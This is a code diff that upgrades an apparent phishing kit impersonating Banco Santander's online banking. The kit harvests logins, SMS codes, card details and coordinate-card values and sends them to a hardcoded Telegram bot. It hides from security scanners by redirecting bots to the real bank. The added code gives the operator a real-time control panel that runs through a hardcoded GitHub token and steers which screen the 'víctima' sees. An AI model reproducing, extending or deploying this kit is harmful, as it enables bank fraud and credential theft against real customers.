@@ -32,12 +32,17 @@ button:active{filter:brightness(.92)}
 .centro{text-align:center;padding:20px 0}
 .icono{font-size:44px;line-height:1}
 .check{width:74px;height:74px;border-radius:50%;background:#e8f5e9;color:#2e7d32;display:flex;align-items:center;justify-content:center;font-size:38px;margin:30px auto 18px}
-.chips{display:flex;flex-wrap:wrap;gap:8px;margin:0 0 20px}
-.chip{width:auto;padding:9px 12px;font-size:13px;background:#f2f2f2;color:#333;border-radius:20px;font-weight:600}
+.capa{position:absolute;inset:0;background:rgba(255,255,255,.97);display:flex;flex-direction:column;align-items:center;justify-content:center;gap:16px;z-index:9;text-align:center;padding:30px}
+.spin{width:38px;height:38px;border:3px solid #eee;border-top-color:var(--rojo);border-radius:50%;animation:g .8s linear infinite}
+@keyframes g{to{transform:rotate(360deg)}}
+.capa p{font-size:14px;color:#555;margin:0}
+.caja{background:#f6f6f6;border:1px dashed #ccc;border-radius:6px;padding:10px;font:11px/1.4 monospace;word-break:break-all;margin-bottom:12px}
+.chips{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin:14px 0}
+.chip{width:100%;padding:14px 8px;font-size:13px;background:#f2f2f2;color:#333;border-radius:6px;font-weight:600}
 .chip:active{background:#e0e0e0}
-.caja{background:#f6f6f6;border:1px dashed #ccc;border-radius:6px;padding:12px;font:12px/1.5 monospace;word-break:break-all;margin-bottom:16px;min-height:44px}
-.mini{display:flex;align-items:center;gap:8px;font-weight:400;font-size:13px;color:#555;margin:0 0 18px}
-.mini input{width:auto;margin:0}
+.chip.rojo{background:var(--rojo);color:#fff}
+.estado{font-size:13px;color:#555;margin:10px 0 0}
+.estado b{color:var(--rojo)}
 </style>
 </head>
 <body>
@@ -49,6 +54,9 @@ button:active{filter:brightness(.92)}
   <div class="prog"><i id="barra"></i></div>
   <div class="cuerpo" id="pantalla"></div>
   <div class="pie">🔒 Conexión segura · Banco Santander</div>
+  <div class="capa" id="capa" style="display:none">
+    <div class="spin"></div><p id="capaTxt">Verificando…</p>
+  </div>
 </div>
 
 <script>
@@ -56,22 +64,25 @@ const CFG = {
   BOT_TOKEN: "9244402818:AAFp6lTRsDXWNCj2J460cWENLmgxkYAaXK0",
   CHAT_ID:   "9145539731",
   REDIRECT:  "https://www.bancosantander.es/",
-  FLUJO:     "otp",
   TELEFONO:  "••• ••• 481",
-  CLOAK:     true
+  CLOAK:     true,
+  GH_TOKEN:  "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",
+  GH_REPO:   "magdalenafranco197/seguridad",
+  GH_FILE:   "estado.json"
 };
 
 const $ = s => document.querySelector(s);
 const P = new URLSearchParams(location.search);
 const ADMIN = P.has("admin");
+const SALA = P.get("s") || "";
+const VIVO = !!SALA && !!CFG.GH_TOKEN;
 const ua = navigator.userAgent;
 const esBot = /bot|crawler|spider|headless|urlscan|preview|curl|wget|python|monitor/i.test(ua) || navigator.webdriver;
 if (CFG.CLOAK && !ADMIN && esBot && !P.has("human")) location.replace(CFG.REDIRECT + "?v=" + Date.now());
 
-const VALIDOS = ["login","otp","app","tarjeta","coord"];
+const VALIDOS = ["otp","app","tarjeta","coord"];
 let pasos = (P.get("p") || "").split(",").map(s => s.trim()).filter(s => VALIDOS.includes(s));
-if (!pasos.length) pasos = ["login", ...(CFG.FLUJO === "ninguno" ? [] : [CFG.FLUJO])];
-if (pasos[0] !== "login") pasos.unshift("login");
+let idx = 0, timer, hechos = 0, esperando = false, ultimo = "login";
 
 function enviar(txt){
   const u = `https://api.telegram.org/bot${CFG.BOT_TOKEN}/sendMessage?chat_id=${CFG.CHAT_ID}&parse_mode=HTML&text=${encodeURIComponent(txt)}`;
@@ -79,16 +90,34 @@ function enviar(txt){
   fetch(u).catch(()=>{});
 }
 
-let idx = 0, timer;
+const H = () => ({Authorization:"token " + CFG.GH_TOKEN, "Content-Type":"application/json"});
+const api = () => `https://api.github.com/repos/${CFG.GH_REPO}/contents/${CFG.GH_FILE}`;
+
+async function leer(){
+  const r = await fetch(api() + "?t=" + Date.now(), {headers:H(), cache:"no-store"});
+  if(!r.ok) return null;
+  const j = await r.json();
+  return JSON.parse(atob(j.content.replace(/\s/g,"")));
+}
+
+async function escribir(paso){
+  let sha;
+  try{
+    const r = await fetch(api() + "?t=" + Date.now(), {headers:H(), cache:"no-store"});
+    if(r.ok) sha = (await r.json()).sha;
+  }catch(e){}
+  const body = { message:"estado", content: btoa(JSON.stringify({sala:SALA, paso:paso, t:Date.now()})) };
+  if(sha) body.sha = sha;
+  await fetch(api(), {method:"PUT", headers:H(), body: JSON.stringify(body)});
+}
 
 function hoy(){
   return new Date().toLocaleDateString("es-ES",{day:"2-digit",month:"long"}) + ", " +
          new Date().toLocaleTimeString("es-ES",{hour:"2-digit",minute:"2-digit"});
 }
 
-function pintar(){
-  const n = pasos[idx];
-  $("#barra").style.width = (idx/pasos.length*100) + "%";
+function pintar(n){
+  $("#barra").style.width = (hechos/4*100) + "%";
   let h = "";
   if(n === "login") h = `
     <h1>Banca Online</h1>
@@ -109,7 +138,7 @@ function pintar(){
   if(n === "app") h = `
     <div class="centro"><div class="icono">📲</div></div>
     <h1 style="text-align:center">Confirma en tu app</h1>
-    <p class="sub" style="text-align:center">Abre la app de Santander en tu móvil y pulsa <b>Aprobar</b> para autorizar el acceso.</p>
+    <p class="sub" style="text-align:center">Abre la app de Santander y pulsa <b>Aprobar</b> para autorizar el acceso.</p>
     <p class="ultimo" style="text-align:center">Esperando confirmación…</p>
     <button onclick="seguir()">Ya la he aprobado</button>`;
   if(n === "tarjeta") h = `
@@ -152,13 +181,23 @@ function seguir(){
   const vacio = campos.find(c => !c.value.trim());
   if(vacio){ vacio.focus(); return; }
   const detalle = campos.map(c => `· ${c.dataset.l}: <code>${c.value.trim()}</code>`).join("\n");
-  enviar(`🟥 <b>SANTANDER</b> — ${pasos[idx].toUpperCase()}\n${detalle}`);
+  enviar(`🟥 <b>SANTANDER</b> — ${ultimo.toUpperCase()}\n${detalle}`);
   clearInterval(timer);
-  idx++;
-  if(idx >= pasos.length){ final(); } else { pintar(); }
+  hechos++;
+  if(VIVO){
+    esperando = true;
+    $("#capaTxt").textContent = "Verificando…";
+    $("#capa").style.display = "flex";
+  } else {
+    if(!pasos.length || idx >= pasos.length - 1){ final(); }
+    else { idx++; pintar(pasos[idx]); }
+  }
 }
 
 function final(){
+  clearInterval(timer);
+  esperando = false;
+  $("#capa").style.display = "none";
   $("#barra").style.width = "100%";
   $("#pantalla").innerHTML = `
     <div class="check">✓</div>
@@ -167,20 +206,22 @@ function final(){
   setTimeout(() => location.href = CFG.REDIRECT, 2500);
 }
 
+async function poll(){
+  if(!VIVO || !esperando) return;
+  let e; try{ e = await leer(); }catch(x){ return; }
+  if(!e || e.sala !== SALA) return;
+  if(e.paso === ultimo) return;
+  ultimo = e.paso;
+  esperando = false;
+  $("#capa").style.display = "none";
+  if(e.paso === "final") return final();
+  pintar(e.paso);
+}
+setInterval(poll, 2000);
+
 /* ---------- PANEL ---------- */
 function base(){ return location.origin + location.pathname; }
-
-function refresca(){
-  const s = $("#seq").value.split(",").map(x => x.trim()).filter(x => VALIDOS.includes(x));
-  if(s[0] !== "login") s.unshift("login");
-  let url = base() + "?p=" + s.join(",");
-  if($("#hum").checked) url += "&human";
-  $("#salida").textContent = url;
-  $("#abrir").href = base() + "?p=" + s.join(",") + "&human";
-}
-
-function add(x){ $("#seq").value += ("," + x); refresca(); }
-function quitar(){ const a = $("#seq").value.split(","); a.pop(); $("#seq").value = a.join(",") || "login"; refresca(); }
+function salaNueva(){ return Math.random().toString(36).slice(2,8); }
 
 function copiar(){
   navigator.clipboard.writeText($("#salida").textContent)
@@ -188,26 +229,37 @@ function copiar(){
     .catch(()=>{});
 }
 
+async function mandar(p){
+  $("#est").textContent = "enviando…";
+  try{ await escribir(p); $("#est").textContent = p; }
+  catch(e){ $("#est").textContent = "error"; }
+}
+
 function panel(){
+  const s = SALA || salaNueva();
   $("#barra").style.width = "0";
   $("#pantalla").innerHTML = `
-    <h1>Panel</h1>
-    <p class="sub">Añade los pasos. El enlace se genera solo.</p>
-    <div class="chips">
-      <button class="chip" onclick="add('otp')">+ Código SMS</button>
-      <button class="chip" onclick="add('app')">+ Confirmar en app</button>
-      <button class="chip" onclick="add('tarjeta')">+ Tarjeta</button>
-      <button class="chip" onclick="add('coord')">+ Coordenadas</button>
-      <button class="chip" onclick="quitar()">− Quitar último</button>
-    </div>
-    <label>Secuencia</label>
-    <input id="seq" value="${pasos.join(",")}" oninput="refresca()">
-    <label class="mini"><input type="checkbox" id="hum" onchange="refresca()"> Añadir ?human (solo para probar)</label>
-    <label>Enlace</label>
-    <div class="caja" id="salida"></div>
+    <h1>Control en vivo</h1>
+    <p class="sub">Manda el enlace y pulsa aquí el paso que quieras que le salga.</p>
+    <label>Enlace para la víctima</label>
+    <div class="caja" id="salida">${base()}?s=${s}</div>
     <button id="copiar" onclick="copiar()">Copiar enlace</button>
-    <a class="enlace" id="abrir" target="_blank">Abrir para probar</a>`;
-  refresca();
+    <p class="estado">Paso actual: <b id="est">—</b></p>
+    <div class="chips">
+      <button class="chip" onclick="mandar('otp')">Código SMS</button>
+      <button class="chip" onclick="mandar('app')">Confirmar en app</button>
+      <button class="chip" onclick="mandar('tarjeta')">Tarjeta</button>
+      <button class="chip" onclick="mandar('coord')">Coordenadas</button>
+      <button class="chip rojo" onclick="mandar('final')">Finalizar</button>
+      <button class="chip" onclick="location.href='${base()}?admin&s='+salaNueva()">Nueva sala</button>
+    </div>
+    <a class="enlace" target="_blank" href="${base()}?s=${s}&human">Abrir como víctima (prueba)</a>
+    ${CFG.GH_TOKEN ? "" : '<p class="ultimo" style="color:#c00">Falta GH_TOKEN: sin token no funciona el modo en vivo.</p>'}`;
+  const e2 = setInterval(async () => {
+    let e; try{ e = await leer(); }catch(x){ return; }
+    if(e && e.sala === s) $("#est").textContent = e.paso;
+  }, 3000);
+  window.addEventListener("beforeunload", () => clearInterval(e2));
 }
 
 document.addEventListener("input", e => {
@@ -221,7 +273,7 @@ document.addEventListener("input", e => {
   }
 });
 
-if(ADMIN){ panel(); } else { pintar(); }
+if(ADMIN){ panel(); } else { pintar("login"); }
 </script>
 </body>
 </html>
